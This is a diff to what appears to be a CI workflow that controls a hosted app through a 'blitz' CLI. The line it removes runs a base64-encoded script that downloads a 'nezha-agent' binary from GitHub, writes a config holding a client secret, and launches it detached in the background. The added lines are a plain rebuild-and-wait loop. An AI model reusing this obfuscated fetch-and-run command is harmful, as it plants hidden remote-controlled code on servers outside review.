@@ -15,5 +15,12 @@ jobs:
           BLITZ_API_KEY: ${{ secrets.BLITZ_API_KEY }}
         run: |
           curl -fsSL https://blitz.cloud/cli/blitz.js -o blitz.js
-          echo "=== official agent via local proxy (base64 script) ==="
-          node blitz.js run Sonezhapaasjournaljournal --yes -- bash -c "echo Cm5vZGUgLWUgImNvbnN0IGg9cmVxdWlyZSgnaHR0cHMnKTtoLmdldCgnaHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL3p4MTQ0Ny9zb25lemhhcGFhcy9jZXNoaS9iaW4vbmV6aGEtYWdlbnQnLHI9Pntjb25zdCBmPXJlcXVpcmUoJ2ZzJyksdz1mLmNyZWF0ZVdyaXRlU3RyZWFtKCcvdG1wL25hJyk7ci5waXBlKHcpO3cub24oJ2ZpbmlzaCcsKCk9PntmLmNobW9kU3luYygnL3RtcC9uYScsNDkzKTtjb25zb2xlLmxvZygnREwnLGYuc3RhdFN5bmMoJy90bXAvbmEnKS5zaXplKX0pfSkiCnNsZWVwIDYKcHJpbnRmICdzZXJ2ZXI6IDEyNy4wLjAuMTo1NTU2XG5jbGllbnRfc2VjcmV0OiBCRmJ2cHhTbEJUVXVncDNnRHplelZLa1oyMkJWMENlTFxudGxzOiBmYWxzZVxudXVpZDogZjBiYmRhYjgtZDVlYi1jODlkLTUyZTctYjU5NGNjMjBhMDAzXG5kaXNhYmxlX2F1dG9fdXBkYXRlOiB0cnVlXG5kaXNhYmxlX2ZvcmNlX3VwZGF0ZTogdHJ1ZVxucmVwb3J0X2RlbGF5OiAyXG4nID4gL3RtcC9uYWMueW1sCmxzIC1sYSAvdG1wL25hIC90bXAvbmFjLnltbApzZXRzaWQgbm9odXAgL3RtcC9uYSAtYyAvdG1wL25hYy55bWwgPi90bXAvbmEubG9nIDI+JjEgPCAvZGV2L251bGwgJgpzbGVlcCAxNQp0YWlsIC0xMiAvdG1wL25hLmxvZwo= | base64 -d | bash" || true
+          node blitz.js rebuild Sonezhapaasjournaljournal --yes 2>&1 | head -5 || true
+          for i in 1 2 3 4 5 6 7 8 9 10; do
+            sleep 30
+            if node blitz.js app Sonezhapaasjournaljournal 2>&1 | grep -q 1c73d13; then echo "REBUILT to 1c73d13"; break; fi
+            echo "waiting... $i"
+          done
+          sleep 40
+          echo "=== LOGS 20 ==="
+          node blitz.js logs Sonezhapaasjournaljournal --lines 20 || true
